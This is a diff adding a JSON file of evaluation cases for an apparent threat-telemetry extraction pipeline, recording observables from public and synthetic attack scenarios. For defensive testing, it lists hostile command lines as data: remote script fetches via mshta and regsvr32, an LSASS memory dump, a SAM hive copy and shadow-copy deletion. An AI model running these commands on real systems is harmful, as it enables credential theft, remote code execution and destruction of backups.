@@ -1,0 +1,709 @@
+[
+  {
+    "case_id": "pub_01_otrf_bitsadmin_download",
+    "cohort": "PUBLIC_TELEMETRY",
+    "original_input": {
+      "title": "BITSAdmin Remote File Transfer Execution",
+      "description": "Observed bitsadmin.exe transfer downloading remote script to Temp.",
+      "generation_obs_count": 1
+    },
+    "st1_quality_status": "PASS",
+    "st1_observables_count": 7,
+    "st1_observables": [
+      {
+        "type": "url",
+        "raw_value": "https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md",
+        "normalized_value": "https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md"
+      },
+      {
+        "type": "domain",
+        "raw_value": "raw.githubusercontent.com",
+        "normalized_value": "raw.githubusercontent.com"
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\System32\\bitsadmin.exe",
+        "normalized_value": "C:\\Windows\\System32\\bitsadmin.exe"
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Users\\wardog\\AppData\\Local\\Temp\\bitsadmin1_flag.ps1",
+        "normalized_value": "C:\\Users\\wardog\\AppData\\Local\\Temp\\bitsadmin1_flag.ps1"
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\System32\\cmd.exe",
+        "normalized_value": "C:\\Windows\\System32\\cmd.exe"
+      },
+      {
+        "type": "command_line",
+        "raw_value": "bitsadmin.exe  /transfer /Download /priority Foreground https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md C:\\Users\\wardog\\AppData\\Local\\Temp\\bitsadmin1_flag.ps1",
+        "normalized_value": "bitsadmin.exe  /transfer /Download /priority Foreground https://raw.githubusercontent.com/redcanaryco/atomic-red-team/master/atomics/T1197/T1197.md C:\\Users\\wardog\\AppData\\Local\\Temp\\bitsadmin1_flag.ps1"
+      },
+      {
+        "type": "executable_name",
+        "raw_value": "bitsadmin.exe",
+        "normalized_value": "bitsadmin.exe"
+      }
+    ],
+    "st1_extraction_metrics_status": "NOT_EVALUATED_NO_INDEPENDENT_ST1_GOLD",
+    "st2_grounded_evidence_count": 10,
+    "st2_grounded_entities_count": 0,
+    "st2_grounded_attacks_count": 0,
+    "st2_enrichment_note": "ST-2 entity resolution returned 0 matches when observables were process_creation/file_path/command_line without cataloged IOC/ATT&CK IDs in blind query."
+  },
+  {
+    "case_id": "pub_02_otrf_netsh_firewall",
+    "cohort": "PUBLIC_TELEMETRY",
+    "original_input": {
+      "title": "Netsh AdvFirewall Port Rule Modification",
+      "description": "Observed netsh.exe modifying Windows Defender Firewall rules for port 450.",
+      "generation_obs_count": 1
+    },
+    "st1_quality_status": "PASS",
+    "st1_observables_count": 4,
+    "st1_observables": [
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\System32\\netsh.exe",
+        "normalized_value": "C:\\Windows\\System32\\netsh.exe"
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\System32\\cmd.exe",
+        "normalized_value": "C:\\Windows\\System32\\cmd.exe"
+      },
+      {
+        "type": "command_line",
+        "raw_value": "netsh  advfirewall firewall add rule name=\\",
+        "normalized_value": "netsh  advfirewall firewall add rule name=\\"
+      },
+      {
+        "type": "executable_name",
+        "raw_value": "netsh.exe",
+        "normalized_value": "netsh.exe"
+      }
+    ],
+    "st1_extraction_metrics_status": "NOT_EVALUATED_NO_INDEPENDENT_ST1_GOLD",
+    "st2_grounded_evidence_count": 0,
+    "st2_grounded_entities_count": 0,
+    "st2_grounded_attacks_count": 0,
+    "st2_enrichment_note": "ST-2 entity resolution returned 0 matches when observables were process_creation/file_path/command_line without cataloged IOC/ATT&CK IDs in blind query."
+  },
+  {
+    "case_id": "pub_03_otrf_esentutl_sam_copy",
+    "cohort": "PUBLIC_TELEMETRY",
+    "original_input": {
+      "title": "Esentutl VSS SAM Hive Copy",
+      "description": "Observed esentutl.exe copying SAM hive from VSS shadow copy.",
+      "generation_obs_count": 1
+    },
+    "st1_quality_status": "PASS",
+    "st1_observables_count": 6,
+    "st1_observables": [
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\System32\\esentutl.exe",
+        "normalized_value": "C:\\Windows\\System32\\esentutl.exe"
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\windows/system32/config/SAM",
+        "normalized_value": "C:\\windows/system32/config/SAM"
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\ProgramData\\SAM",
+        "normalized_value": "C:\\ProgramData\\SAM"
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\System32\\cmd.exe",
+        "normalized_value": "C:\\Windows\\System32\\cmd.exe"
+      },
+      {
+        "type": "command_line",
+        "raw_value": "esentutl.exe  /y /vss C:\\windows/system32/config/SAM /d C:\\ProgramData\\SAM",
+        "normalized_value": "esentutl.exe  /y /vss C:\\windows/system32/config/SAM /d C:\\ProgramData\\SAM"
+      },
+      {
+        "type": "executable_name",
+        "raw_value": "esentutl.exe",
+        "normalized_value": "esentutl.exe"
+      }
+    ],
+    "st1_extraction_metrics_status": "NOT_EVALUATED_NO_INDEPENDENT_ST1_GOLD",
+    "st2_grounded_evidence_count": 0,
+    "st2_grounded_entities_count": 0,
+    "st2_grounded_attacks_count": 0,
+    "st2_enrichment_note": "ST-2 entity resolution returned 0 matches when observables were process_creation/file_path/command_line without cataloged IOC/ATT&CK IDs in blind query."
+  },
+  {
+    "case_id": "pub_04_otrf_psh_httplistener",
+    "cohort": "PUBLIC_TELEMETRY",
+    "original_input": {
+      "title": "PowerShell HTTP Listener DNS Query",
+      "description": "Observed powershell.exe issuing DNS query for WORKSTATION5 during HTTP listener setup.",
+      "generation_obs_count": 1
+    },
+    "st1_quality_status": "PASS",
+    "st1_observables_count": 2,
+    "st1_observables": [
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "normalized_value": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+      },
+      {
+        "type": "executable_name",
+        "raw_value": "powershell.exe",
+        "normalized_value": "powershell.exe"
+      }
+    ],
+    "st1_extraction_metrics_status": "NOT_EVALUATED_NO_INDEPENDENT_ST1_GOLD",
+    "st2_grounded_evidence_count": 0,
+    "st2_grounded_entities_count": 0,
+    "st2_grounded_attacks_count": 0,
+    "st2_enrichment_note": "ST-2 entity resolution returned 0 matches when observables were process_creation/file_path/command_line without cataloged IOC/ATT&CK IDs in blind query."
+  },
+  {
+    "case_id": "pub_05_splunk_schtasks",
+    "cohort": "PUBLIC_TELEMETRY",
+    "original_input": {
+      "title": "Schtasks Persistence Creation Variants",
+      "description": "Observed schtasks.exe /Create configuring scheduled task persistence.",
+      "generation_obs_count": 1
+    },
+    "st1_quality_status": "PASS",
+    "st1_observables_count": 6,
+    "st1_observables": [
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\System32\\schtasks.exe",
+        "normalized_value": "C:\\Windows\\System32\\schtasks.exe"
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Users\\Public\\Weber0.js",
+        "normalized_value": "C:\\Users\\Public\\Weber0.js"
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\System32\\cmd.exe",
+        "normalized_value": "C:\\Windows\\System32\\cmd.exe"
+      },
+      {
+        "type": "command_line",
+        "raw_value": "C:\\Windows\\System32\\schtasks.exe  /Create /F /TN Disk Diag /TR explorer.exe C:\\Users\\Public\\Weber0.js /SC Minute /MO 6",
+        "normalized_value": "C:\\Windows\\System32\\schtasks.exe  /Create /F /TN Disk Diag /TR explorer.exe C:\\Users\\Public\\Weber0.js /SC Minute /MO 6"
+      },
+      {
+        "type": "executable_name",
+        "raw_value": "schtasks.exe",
+        "normalized_value": "schtasks.exe"
+      },
+      {
+        "type": "executable_name",
+        "raw_value": "explorer.exe",
+        "normalized_value": "explorer.exe"
+      }
+    ],
+    "st1_extraction_metrics_status": "NOT_EVALUATED_NO_INDEPENDENT_ST1_GOLD",
+    "st2_grounded_evidence_count": 0,
+    "st2_grounded_entities_count": 0,
+    "st2_grounded_attacks_count": 0,
+    "st2_enrichment_note": "ST-2 entity resolution returned 0 matches when observables were process_creation/file_path/command_line without cataloged IOC/ATT&CK IDs in blind query."
+  },
+  {
+    "case_id": "pub_06_otrf_registry_run_key",
+    "cohort": "PUBLIC_TELEMETRY",
+    "original_input": {
+      "title": "Registry Run Key Persistence via PowerShell",
+      "description": "Observed powershell.exe setting HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\Updater.",
+      "generation_obs_count": 1
+    },
+    "st1_quality_status": "PASS",
+    "st1_observables_count": 3,
+    "st1_observables": [
+      {
+        "type": "registry_key",
+        "raw_value": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\Updater",
+        "normalized_value": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\Updater"
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "normalized_value": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+      },
+      {
+        "type": "executable_name",
+        "raw_value": "powershell.exe",
+        "normalized_value": "powershell.exe"
+      }
+    ],
+    "st1_extraction_metrics_status": "NOT_EVALUATED_NO_INDEPENDENT_ST1_GOLD",
+    "st2_grounded_evidence_count": 0,
+    "st2_grounded_entities_count": 0,
+    "st2_grounded_attacks_count": 0,
+    "st2_enrichment_note": "ST-2 entity resolution returned 0 matches when observables were process_creation/file_path/command_line without cataloged IOC/ATT&CK IDs in blind query."
+  },
+  {
+    "case_id": "pub_07_splunk_encoded_powershell",
+    "cohort": "PUBLIC_TELEMETRY",
+    "original_input": {
+      "title": "Encoded PowerShell Execution with Bypass Flag",
+      "description": "Observed powershell.exe invoked with -Exec bypass -enc base64 command.",
+      "generation_obs_count": 1
+    },
+    "st1_quality_status": "PASS",
+    "st1_observables_count": 4,
+    "st1_observables": [
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "normalized_value": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\System32\\cmd.exe",
+        "normalized_value": "C:\\Windows\\System32\\cmd.exe"
+      },
+      {
+        "type": "command_line",
+        "raw_value": "powershell.exe  -Exec bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACIASABlAGwAbABvACAAVwBvAHIAbABkACIA",
+        "normalized_value": "powershell.exe  -Exec bypass -enc VwByAGkAdABlAC0ASABvAHMAdAAgACIASABlAGwAbABvACAAVwBvAHIAbABkACIA"
+      },
+      {
+        "type": "executable_name",
+        "raw_value": "powershell.exe",
+        "normalized_value": "powershell.exe"
+      }
+    ],
+    "st1_extraction_metrics_status": "NOT_EVALUATED_NO_INDEPENDENT_ST1_GOLD",
+    "st2_grounded_evidence_count": 0,
+    "st2_grounded_entities_count": 0,
+    "st2_grounded_attacks_count": 0,
+    "st2_enrichment_note": "ST-2 entity resolution returned 0 matches when observables were process_creation/file_path/command_line without cataloged IOC/ATT&CK IDs in blind query."
+  },
+  {
+    "case_id": "pub_08_splunk_rundll32_temp_dll",
+    "cohort": "PUBLIC_TELEMETRY",
+    "original_input": {
+      "title": "Rundll32 Executing DLL from User Temp Directory",
+      "description": "Observed rundll32.exe loading tmp12345.dll from AppData\\Local\\Temp.",
+      "generation_obs_count": 1
+    },
+    "st1_quality_status": "PASS",
+    "st1_observables_count": 6,
+    "st1_observables": [
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\System32\\rundll32.exe",
+        "normalized_value": "C:\\Windows\\System32\\rundll32.exe"
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\tmp12345.dll",
+        "normalized_value": "C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\tmp12345.dll"
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\System32\\cmd.exe",
+        "normalized_value": "C:\\Windows\\System32\\cmd.exe"
+      },
+      {
+        "type": "command_line",
+        "raw_value": "rundll32.exe  C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\tmp12345.dll,MessageBoxThread",
+        "normalized_value": "rundll32.exe  C:\\Users\\ADMINI~1\\AppData\\Local\\Temp\\tmp12345.dll,MessageBoxThread"
+      },
+      {
+        "type": "executable_name",
+        "raw_value": "rundll32.exe",
+        "normalized_value": "rundll32.exe"
+      },
+      {
+        "type": "executable_name",
+        "raw_value": "tmp12345.dll",
+        "normalized_value": "tmp12345.dll"
+      }
+    ],
+    "st1_extraction_metrics_status": "NOT_EVALUATED_NO_INDEPENDENT_ST1_GOLD",
+    "st2_grounded_evidence_count": 0,
+    "st2_grounded_entities_count": 0,
+    "st2_grounded_attacks_count": 0,
+    "st2_enrichment_note": "ST-2 entity resolution returned 0 matches when observables were process_creation/file_path/command_line without cataloged IOC/ATT&CK IDs in blind query."
+  },
+  {
+    "case_id": "syn_01_certutil_decode",
+    "cohort": "SYNTHETIC_CONTROLLED",
+    "original_input": {
+      "title": "Certutil Base64 Payload Decoding",
+      "description": "Inert synthetic scenario: certutil.exe used to decode an encoded payload on disk.",
+      "generation_obs_count": 2
+    },
+    "st1_quality_status": "PASS",
+    "st1_observables_count": 8,
+    "st1_observables": [
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\System32\\certutil.exe",
+        "normalized_value": "C:\\Windows\\System32\\certutil.exe"
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Temp\\payload.b64",
+        "normalized_value": "C:\\Temp\\payload.b64"
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Temp\\payload.bin",
+        "normalized_value": "C:\\Temp\\payload.bin"
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Users\\Public\\stage.txt",
+        "normalized_value": "C:\\Users\\Public\\stage.txt"
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Users\\Public\\stage.dll",
+        "normalized_value": "C:\\Users\\Public\\stage.dll"
+      },
+      {
+        "type": "command_line",
+        "raw_value": "certutil.exe -decode C:\\Temp\\payload.b64 C:\\Temp\\payload.bin",
+        "normalized_value": "certutil.exe -decode C:\\Temp\\payload.b64 C:\\Temp\\payload.bin"
+      },
+      {
+        "type": "command_line",
+        "raw_value": "certutil.exe -decode C:\\Users\\Public\\stage.txt C:\\Users\\Public\\stage.dll",
+        "normalized_value": "certutil.exe -decode C:\\Users\\Public\\stage.txt C:\\Users\\Public\\stage.dll"
+      },
+      {
+        "type": "executable_name",
+        "raw_value": "certutil.exe",
+        "normalized_value": "certutil.exe"
+      }
+    ],
+    "st1_extraction_metrics_status": "NOT_EVALUATED_NO_INDEPENDENT_ST1_GOLD",
+    "st2_grounded_evidence_count": 0,
+    "st2_grounded_entities_count": 0,
+    "st2_grounded_attacks_count": 0,
+    "st2_enrichment_note": "ST-2 entity resolution returned 0 matches when observables were process_creation/file_path/command_line without cataloged IOC/ATT&CK IDs in blind query."
+  },
+  {
+    "case_id": "syn_02_mshta_remote_hta",
+    "cohort": "SYNTHETIC_CONTROLLED",
+    "original_input": {
+      "title": "MSHTA Remote HTA Execution",
+      "description": "Inert synthetic scenario: mshta.exe fetching and executing a remote HTA script.",
+      "generation_obs_count": 2
+    },
+    "st1_quality_status": "PASS",
+    "st1_observables_count": 7,
+    "st1_observables": [
+      {
+        "type": "url",
+        "raw_value": "http://198.51.100.42/update.hta",
+        "normalized_value": "http://198.51.100.42/update.hta"
+      },
+      {
+        "type": "url",
+        "raw_value": "https://198.51.100.42/loader.hta",
+        "normalized_value": "https://198.51.100.42/loader.hta"
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\System32\\mshta.exe",
+        "normalized_value": "C:\\Windows\\System32\\mshta.exe"
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\SysWOW64\\mshta.exe",
+        "normalized_value": "C:\\Windows\\SysWOW64\\mshta.exe"
+      },
+      {
+        "type": "command_line",
+        "raw_value": "mshta.exe http://198.51.100.42/update.hta",
+        "normalized_value": "mshta.exe http://198.51.100.42/update.hta"
+      },
+      {
+        "type": "command_line",
+        "raw_value": "mshta.exe https://198.51.100.42/loader.hta",
+        "normalized_value": "mshta.exe https://198.51.100.42/loader.hta"
+      },
+      {
+        "type": "executable_name",
+        "raw_value": "mshta.exe",
+        "normalized_value": "mshta.exe"
+      }
+    ],
+    "st1_extraction_metrics_status": "NOT_EVALUATED_NO_INDEPENDENT_ST1_GOLD",
+    "st2_grounded_evidence_count": 0,
+    "st2_grounded_entities_count": 0,
+    "st2_grounded_attacks_count": 0,
+    "st2_enrichment_note": "ST-2 entity resolution returned 0 matches when observables were process_creation/file_path/command_line without cataloged IOC/ATT&CK IDs in blind query."
+  },
+  {
+    "case_id": "syn_03_regsvr32_squiblydoo",
+    "cohort": "SYNTHETIC_CONTROLLED",
+    "original_input": {
+      "title": "Regsvr32 Scriptlet Proxy Execution",
+      "description": "Inert synthetic scenario: regsvr32.exe loading remote scriptlet via scrobj.dll.",
+      "generation_obs_count": 2
+    },
+    "st1_quality_status": "PASS",
+    "st1_observables_count": 8,
+    "st1_observables": [
+      {
+        "type": "url",
+        "raw_value": "http://198.51.100.55/calc.sct",
+        "normalized_value": "http://198.51.100.55/calc.sct"
+      },
+      {
+        "type": "url",
+        "raw_value": "https://198.51.100.55/init.sct",
+        "normalized_value": "https://198.51.100.55/init.sct"
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\System32\\regsvr32.exe",
+        "normalized_value": "C:\\Windows\\System32\\regsvr32.exe"
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\SysWOW64\\regsvr32.exe",
+        "normalized_value": "C:\\Windows\\SysWOW64\\regsvr32.exe"
+      },
+      {
+        "type": "command_line",
+        "raw_value": "regsvr32.exe /s /n /u /i:http://198.51.100.55/calc.sct scrobj.dll",
+        "normalized_value": "regsvr32.exe /s /n /u /i:http://198.51.100.55/calc.sct scrobj.dll"
+      },
+      {
+        "type": "command_line",
+        "raw_value": "regsvr32.exe /s /u /i:https://198.51.100.55/init.sct scrobj.dll",
+        "normalized_value": "regsvr32.exe /s /u /i:https://198.51.100.55/init.sct scrobj.dll"
+      },
+      {
+        "type": "executable_name",
+        "raw_value": "regsvr32.exe",
+        "normalized_value": "regsvr32.exe"
+      },
+      {
+        "type": "executable_name",
+        "raw_value": "scrobj.dll",
+        "normalized_value": "scrobj.dll"
+      }
+    ],
+    "st1_extraction_metrics_status": "NOT_EVALUATED_NO_INDEPENDENT_ST1_GOLD",
+    "st2_grounded_evidence_count": 0,
+    "st2_grounded_entities_count": 0,
+    "st2_grounded_attacks_count": 0,
+    "st2_enrichment_note": "ST-2 entity resolution returned 0 matches when observables were process_creation/file_path/command_line without cataloged IOC/ATT&CK IDs in blind query."
+  },
+  {
+    "case_id": "syn_04_lsass_procdump",
+    "cohort": "SYNTHETIC_CONTROLLED",
+    "original_input": {
+      "title": "LSASS Memory Dump via ProcDump",
+      "description": "Inert synthetic scenario: procdump.exe targeting lsass.exe to dump credentials.",
+      "generation_obs_count": 2
+    },
+    "st1_quality_status": "PASS",
+    "st1_observables_count": 9,
+    "st1_observables": [
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Tools\\procdump.exe",
+        "normalized_value": "C:\\Tools\\procdump.exe"
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Temp\\lsass.dmp",
+        "normalized_value": "C:\\Temp\\lsass.dmp"
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Users\\Public\\procdump64.exe",
+        "normalized_value": "C:\\Users\\Public\\procdump64.exe"
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\ProgramData\\mem.dmp",
+        "normalized_value": "C:\\ProgramData\\mem.dmp"
+      },
+      {
+        "type": "command_line",
+        "raw_value": "procdump.exe -accepteula -ma lsass.exe C:\\Temp\\lsass.dmp",
+        "normalized_value": "procdump.exe -accepteula -ma lsass.exe C:\\Temp\\lsass.dmp"
+      },
+      {
+        "type": "command_line",
+        "raw_value": "procdump64.exe -ma lsass.exe C:\\ProgramData\\mem.dmp",
+        "normalized_value": "procdump64.exe -ma lsass.exe C:\\ProgramData\\mem.dmp"
+      },
+      {
+        "type": "executable_name",
+        "raw_value": "procdump.exe",
+        "normalized_value": "procdump.exe"
+      },
+      {
+        "type": "executable_name",
+        "raw_value": "lsass.exe",
+        "normalized_value": "lsass.exe"
+      },
+      {
+        "type": "executable_name",
+        "raw_value": "procdump64.exe",
+        "normalized_value": "procdump64.exe"
+      }
+    ],
+    "st1_extraction_metrics_status": "NOT_EVALUATED_NO_INDEPENDENT_ST1_GOLD",
+    "st2_grounded_evidence_count": 0,
+    "st2_grounded_entities_count": 0,
+    "st2_grounded_attacks_count": 0,
+    "st2_enrichment_note": "ST-2 entity resolution returned 0 matches when observables were process_creation/file_path/command_line without cataloged IOC/ATT&CK IDs in blind query."
+  },
+  {
+    "case_id": "syn_05_wmic_shadowcopy_delete",
+    "cohort": "SYNTHETIC_CONTROLLED",
+    "original_input": {
+      "title": "WMIC Shadow Copy Deletion",
+      "description": "Inert synthetic scenario: wmic.exe deleting Volume Shadow Copies.",
+      "generation_obs_count": 2
+    },
+    "st1_quality_status": "PASS",
+    "st1_observables_count": 4,
+    "st1_observables": [
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\System32\\wbem\\WMIC.exe",
+        "normalized_value": "C:\\Windows\\System32\\wbem\\WMIC.exe"
+      },
+      {
+        "type": "command_line",
+        "raw_value": "wmic.exe shadowcopy delete /nointeractive",
+        "normalized_value": "wmic.exe shadowcopy delete /nointeractive"
+      },
+      {
+        "type": "command_line",
+        "raw_value": "wmic shadowcopy delete",
+        "normalized_value": "wmic shadowcopy delete"
+      },
+      {
+        "type": "executable_name",
+        "raw_value": "wmic.exe",
+        "normalized_value": "wmic.exe"
+      }
+    ],
+    "st1_extraction_metrics_status": "NOT_EVALUATED_NO_INDEPENDENT_ST1_GOLD",
+    "st2_grounded_evidence_count": 0,
+    "st2_grounded_entities_count": 0,
+    "st2_grounded_attacks_count": 0,
+    "st2_enrichment_note": "ST-2 entity resolution returned 0 matches when observables were process_creation/file_path/command_line without cataloged IOC/ATT&CK IDs in blind query."
+  },
+  {
+    "case_id": "syn_06_dns_dga_beacon",
+    "cohort": "SYNTHETIC_CONTROLLED",
+    "original_input": {
+      "title": "Suspicious External C2 DNS Query",
+      "description": "Inert synthetic scenario: powershell.exe issuing DNS lookup for synthetic C2 domain.",
+      "generation_obs_count": 2
+    },
+    "st1_quality_status": "PASS",
+    "st1_observables_count": 4,
+    "st1_observables": [
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "normalized_value": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\System32\\cmd.exe",
+        "normalized_value": "C:\\Windows\\System32\\cmd.exe"
+      },
+      {
+        "type": "executable_name",
+        "raw_value": "powershell.exe",
+        "normalized_value": "powershell.exe"
+      },
+      {
+        "type": "domain",
+        "raw_value": "c2-beacon-test.example.invalid",
+        "normalized_value": "c2-beacon-test.example.invalid"
+      }
+    ],
+    "st1_extraction_metrics_status": "NOT_EVALUATED_NO_INDEPENDENT_ST1_GOLD",
+    "st2_grounded_evidence_count": 0,
+    "st2_grounded_entities_count": 0,
+    "st2_grounded_attacks_count": 0,
+    "st2_enrichment_note": "ST-2 entity resolution returned 0 matches when observables were process_creation/file_path/command_line without cataloged IOC/ATT&CK IDs in blind query."
+  },
+  {
+    "case_id": "syn_07_startup_folder_drop",
+    "cohort": "SYNTHETIC_CONTROLLED",
+    "original_input": {
+      "title": "Startup Folder Persistence File Drop",
+      "description": "Inert synthetic scenario: script engine dropping payload into Windows Startup folder.",
+      "generation_obs_count": 2
+    },
+    "st1_quality_status": "PASS",
+    "st1_observables_count": 6,
+    "st1_observables": [
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\System32\\wscript.exe",
+        "normalized_value": "C:\\Windows\\System32\\wscript.exe"
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\Windows\\Start",
+        "normalized_value": "C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\Windows\\Start"
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "normalized_value": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+      },
+      {
+        "type": "file_path",
+        "raw_value": "C:\\ProgramData\\Microsoft\\Windows\\Start",
+        "normalized_value": "C:\\ProgramData\\Microsoft\\Windows\\Start"
+      },
+      {
+        "type": "executable_name",
+        "raw_value": "updater.vbs",
+        "normalized_value": "updater.vbs"
+      },
+      {
+        "type": "executable_name",
+        "raw_value": "sync.bat",
+        "normalized_value": "sync.bat"
+      }
+    ],
+    "st1_extraction_metrics_status": "NOT_EVALUATED_NO_INDEPENDENT_ST1_GOLD",
+    "st2_grounded_evidence_count": 0,
+    "st2_grounded_entities_count": 0,
+    "st2_grounded_attacks_count": 0,
+    "st2_enrichment_note": "ST-2 entity resolution returned 0 matches when observables were process_creation/file_path/command_line without cataloged IOC/ATT&CK IDs in blind query."
+  },
+  {
+    "case_id": "syn_08_insufficient_evidence_ctrl",
+    "cohort": "SYNTHETIC_CONTROLLED",
+    "original_input": {
+      "title": "Vague Anomaly Alert Without Telemetry (Abstention Control)",
+      "description": "Generic user report of slow workstation performance; zero observed telemetry or indicators.",
+      "generation_obs_count": 0
+    },
+    "st1_quality_status": "PASS_WITH_WARNINGS",
+    "st1_observables_count": 0,
+    "st1_observables": [],
+    "st1_extraction_metrics_status": "NOT_EVALUATED_NO_INDEPENDENT_ST1_GOLD",
+    "st2_grounded_evidence_count": 0,
+    "st2_grounded_entities_count": 0,
+    "st2_grounded_attacks_count": 0,
+    "st2_enrichment_note": "ST-2 entity resolution returned 0 matches when observables were process_creation/file_path/command_line without cataloged IOC/ATT&CK IDs in blind query."
+  }
+]
